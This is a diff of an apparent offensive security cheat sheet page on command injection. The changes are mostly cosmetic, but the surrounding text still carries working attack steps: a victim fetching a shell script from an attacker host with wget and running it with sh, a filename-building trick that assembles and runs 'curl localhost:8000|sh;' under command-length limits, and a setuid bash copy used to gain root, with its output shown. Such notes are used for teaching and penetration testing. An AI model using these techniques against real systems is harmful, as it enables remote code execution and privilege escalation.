@@ -22,22 +22,22 @@ If you find a filter or have weird/short input, try simply downloading and then 
 
 {% code title="Attacker" %}
 ```shell-session
-$ mkdir http
-$ nano http/shell.sh  # Can be index.html to do just `wget $YOUR_IP` on the victim
-$ default listen http http
+mkdir http
+nano http/shell.sh  # Can be index.html to do just `wget $YOUR_IP` on the victim
+default listen http http
 ```
 {% endcode %}
 
 {% code title="Victim" %}
 ```shell-session
-$ wget $YOUR_IP/shell.sh
-$ sh shell.sh
+wget $YOUR_IP/shell.sh
+sh shell.sh
 ```
 {% endcode %}
 
 With very limited communication available, you can try a few things:
 
-<pre class="language-shell"><code class="lang-shell"><strong>sleep 10  # Should wait 10 seconds if code is executed
+<pre class="language-shell"><code class="lang-shellscript"><strong>sleep 10  # Should wait 10 seconds if code is executed
 </strong># DNS
 interactsh-client -v  # Start as attacker (https://github.com/projectdiscovery/interactsh)
 
@@ -54,36 +54,36 @@ Sometimes you're limited in the length of the commands you can execute. There is
 The idea goes like this. Using file redirection with `>` you can save files with a name. Then we can slowly build out some letters to form a different command, and we can combine the letters using `dir`. This command just lists the current directory and places them all after each other separated by spaces. Using the `*` wildcard all files in the current directory will be inserted but in alphabetical order. This makes it quite hard to do much right now:
 
 ```shell-session
-$ >dir  # Define dir command
-$ >sl   # ls
-$ >g\>  # >g
-$ >ht-  # -th
-$ *>v   # Execute dir command to file "v"
+>dir  # Define dir command
+>sl   # ls
+>g\>  # >g
+>ht-  # -th
+*>v   # Execute dir command to file "v"
 ```
 
 The `v` file now contains `g> ht- sl`. Reversed this would be `ls -th >g`, which allows us to list the files ordered by **time**. This way we don't have the restriction to have the command be in alphabetical order.&#x20;
 
 ```shell-session
-$ >rev  # Define rev command
-$ *v>x  # * wildcard matching only rev and v files, saving to x
+>rev  # Define rev command
+*v>x  # * wildcard matching only rev and v files, saving to x
 ```
 
 Now `x` contains the desired `ls -th >g` which we can execute whenever we want. Now that the final file will be ordered by time, we can just write out the full payload character by character. Later we will create a file that has all of these separated by a newline, so we need to add a `\` at the end to escape the newline. Let's make `curl localhost:8000|sh;` for example:
 
 ```shell-session
-$ >\;\\
-$ >sh\\
-$ >\|\\
-$ >00\\
-$ >80\\
-$ >t:\\
-$ >os\\
-$ >lh\\
-$ >ca\\
-$ >lo\\
-$ >\ \\
-$ >rl\\
-$ >cu\\
+>\;\\
+>sh\\
+>\|\\
+>00\\
+>80\\
+>t:\\
+>os\\
+>lh\\
+>ca\\
+>lo\\
+>\ \\
+>rl\\
+>cu\\
 ```
 
 In an actual attack, you would send only one `\` at the end, but here in the interactive bash, we need to escape it ourselves. Executing the `ls -th` command we made earlier now, it gives us the desired command with backslashes to escape the newlines:
@@ -116,8 +116,8 @@ dir
 Finally, we can execute the `x` script to do the above command into a file called `g`. Then we can run the g script to actually run the payload that fetches a script from the `localhost:8000` address, of course, this can be any site of your own to host a malicious payload on.&#x20;
 
 ```shell-session
-$ sh x  # ls -th >g
-$ sh g  # Run final payload
+sh x  # ls -th >g
+sh g  # Run final payload
 ```
 
 To automatically run any payload you want, I made the following Python script to showcase the attack and create any payload:
@@ -306,7 +306,7 @@ cp /bin/bash /tmp/bash; chmod +xs /tmp/bash
 ```
 {% endcode %}
 
-<pre class="language-shell-session" data-title="Low-privilege user"><code class="lang-shell-session"><strong>$ /tmp/bash -p  # -p to maintain privileges
+<pre class="language-shellscript" data-title="Low-privilege user"><code class="lang-shellscript"><strong>$ /tmp/bash -p  # -p to maintain privileges
 </strong># id
 uid=1000(user) gid=1000(user) euid=0(root) egid=0(root) groups=0(root),1000(user)
 </code></pre>
